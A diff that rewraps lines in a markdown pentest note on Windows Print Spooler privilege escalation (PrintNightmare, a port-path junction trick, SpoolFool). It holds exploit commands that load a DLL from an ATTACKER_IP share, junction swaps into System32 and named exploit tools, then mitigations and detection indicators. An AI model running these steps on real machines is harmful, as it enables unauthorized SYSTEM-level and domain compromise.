@@ -1,6 +1,9 @@
 # Windows Print Spooler LPE
 
-`spoolsv.exe` runs as `NT AUTHORITY\SYSTEM` by default on all Windows installs including DCs. Three TOCTOU-rooted primitives: DLL load via `AddPrinterDriverEx`, port path junction swap w/ shadow job replay, `SpoolDirectory` junction swap at reinitialization.
+`spoolsv.exe` runs as `NT AUTHORITY\SYSTEM` by default on all Windows installs
+including DCs. Three TOCTOU-rooted primitives: DLL load via
+`AddPrinterDriverEx`, port path junction swap w/ shadow job replay,
+`SpoolDirectory` junction swap at reinitialization.
 
 ## Indicators
 
@@ -17,7 +20,9 @@ Get-PrinterPort | Select-Object Name, PrinterHostAddress
 
 ## Variant 1: AddPrinterDriverEx / Point and Print DLL Load (PrintNightmare)
 
-`AddPrinterDriverEx` callable by non-admin users → Point and Print downloads drivers from attacker-controlled print server w/o privilege checks → DLLs loaded in SYSTEM context.
+`AddPrinterDriverEx` callable by non-admin users → Point and Print downloads
+drivers from attacker-controlled print server w/o privilege checks → DLLs loaded
+in SYSTEM context.
 
 **Setup rogue print server:**
 
@@ -39,7 +44,8 @@ python3 CVE-2021-1675.py 'DOMAIN/user:password@TARGET_IP' '\\ATTACKER_IP\share\e
 # OR: connect to \\ATTACKER_IP\EvilPrinter
 ```
 
-Tools: `cube0x0/CVE-2021-1675`, `calebstewart/CVE-2021-1675`, Mimikatz `misc::printnightmare`.
+Tools: `cube0x0/CVE-2021-1675`, `calebstewart/CVE-2021-1675`, Mimikatz
+`misc::printnightmare`.
 
 **DLL payload:**
 
@@ -66,7 +72,8 @@ Remove-PrinterDriver -Name "Lexmark Universal v2"
 
 ## Variant 2: Port Path TOCTOU via NTFS Junction + Shadow Job Files
 
-Spooler validates port path at creation time but not when shadow job files processed as SYSTEM on restart.
+Spooler validates port path at creation time but not when shadow job files
+processed as SYSTEM on restart.
 
 ```cmd
 :: Step 1: Create writable dir + printer port pointing to file inside it
@@ -79,17 +86,22 @@ mklink /j C:\Users\user\Desktop\temp_dir C:\Windows\System32
 :: Port path now resolves to C:\Windows\System32\ualapi.dll
 ```
 
-- Step 5: Pause printer, queue malicious DLL content as print job → shadow job file persisted
-- Step 6: Restart Spooler → processes shadow job as SYSTEM → writes `ualapi.dll` to `C:\Windows\System32\`
+- Step 5: Pause printer, queue malicious DLL content as print job → shadow job
+  file persisted
+- Step 6: Restart Spooler → processes shadow job as SYSTEM → writes `ualapi.dll`
+  to `C:\Windows\System32\`
 - Step 7: `ualapi.dll` loaded by privileged processes on startup → SYSTEM exec
 
-`ualapi.dll` = canonical phantom DLL — loaded by `spoolsv.exe`, doesn't exist by default on Windows 10.
+`ualapi.dll` = canonical phantom DLL — loaded by `spoolsv.exe`, doesn't exist by
+default on Windows 10.
 
 ---
 
 ## Variant 3: SpoolDirectory TOCTOU via Junction (SpoolFool)
 
-`IsValidSpoolDirectory` validates `SpoolDirectory` at config time (`SetPrinterDataEx`). Directory created at Spooler reinitialization — TOCTOU window.
+`IsValidSpoolDirectory` validates `SpoolDirectory` at config time
+(`SetPrinterDataEx`). Directory created at Spooler reinitialization — TOCTOU
+window.
 
 ```powershell
 # Windows 10/11: INTERACTIVE group has "Manage Server" → no elevation needed
@@ -105,9 +117,11 @@ cmd /c mklink /j C:\spooldir "C:\Windows\System32"
 # Restart Spooler → creates C:\Windows\System32\printers\ w/ world-writable perms
 ```
 
-World-writable `C:\Windows\System32\printers\` → DLL side-loading or other SYSTEM-loaded DLL replacement.
+World-writable `C:\Windows\System32\printers\` → DLL side-loading or other
+SYSTEM-loaded DLL replacement.
 
-Note: if target dir already exists, Spooler doesn't set writable perms (only on creation).
+Note: if target dir already exists, Spooler doesn't set writable perms (only on
+creation).
 
 ---
 
@@ -125,10 +139,18 @@ Get-Service Spooler
 
 ## Key Takeaways
 
-- Spooler enabled by default + runs as SYSTEM = high-value target on any Windows machine, especially DCs
-- Three distinct TOCTOU paths: driver install via `AddPrinterDriverEx`, port path junction + shadow job replay, `SpoolDirectory` junction at reinitialization
-- `AddPrinterDriverEx` requires only low-priv domain account + network access to Spooler RPC (MS-RPRN) — no local access needed
+- Spooler enabled by default + runs as SYSTEM = high-value target on any Windows
+  machine, especially DCs
+- Three distinct TOCTOU paths: driver install via `AddPrinterDriverEx`, port
+  path junction + shadow job replay, `SpoolDirectory` junction at
+  reinitialization
+- `AddPrinterDriverEx` requires only low-priv domain account + network access to
+  Spooler RPC (MS-RPRN) — no local access needed
 - Port/SpoolDirectory TOCTOU require local access + reboot or service restart
-- Disable on servers w/o printing: `Set-Service -Name Spooler -StartupType Disabled`
-- `RestrictDriverInstallationToAdministrators = 1` via Group Policy blocks Variant 1
-- Detect: Spooler event ID 316, unexpected DLLs in spool drivers dir, junction creation in user-writable dirs adjacent to `%WINDIR%`, RPC connections to MS-RPRN from unusual sources
+- Disable on servers w/o printing: `Set-Service -Name Spooler -StartupType
+  Disabled`
+- `RestrictDriverInstallationToAdministrators = 1` via Group Policy blocks
+  Variant 1
+- Detect: Spooler event ID 316, unexpected DLLs in spool drivers dir, junction
+  creation in user-writable dirs adjacent to `%WINDIR%`, RPC connections to
+  MS-RPRN from unusual sources
